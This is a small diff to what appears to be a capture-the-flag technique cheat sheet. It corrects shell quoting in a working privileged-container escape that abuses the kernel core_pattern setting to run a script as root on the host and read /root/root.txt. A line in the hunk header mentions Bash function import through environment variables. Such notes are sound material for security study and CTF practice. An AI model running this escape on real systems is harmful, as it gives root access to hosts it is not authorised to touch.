@@ -246,7 +246,7 @@ Bash imports `BASH_FUNC_<name>%%` as shell functions. The entrypoint's `if [ "$(
 **Host escape from privileged container**: Use `core_pattern` to run commands as root on the host:
 ```bash
 UDIR=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /proc/self/mountinfo | head -1)
-printf '#!/bin/sh\ncat /root/root.txt>%s/flag.txt\n' $UDIR $UDIR>/e.sh && chmod +x /e.sh
+printf '#!/bin/sh\ncat /root/root.txt>%s/flag.txt\n' "$UDIR" >/e.sh && chmod +x /e.sh
 echo "|$UDIR/e.sh">/proc/sys/kernel/core_pattern
 ulimit -c unlimited && bash -c 'kill -11 $$'
 sleep 4 && cat /flag.txt
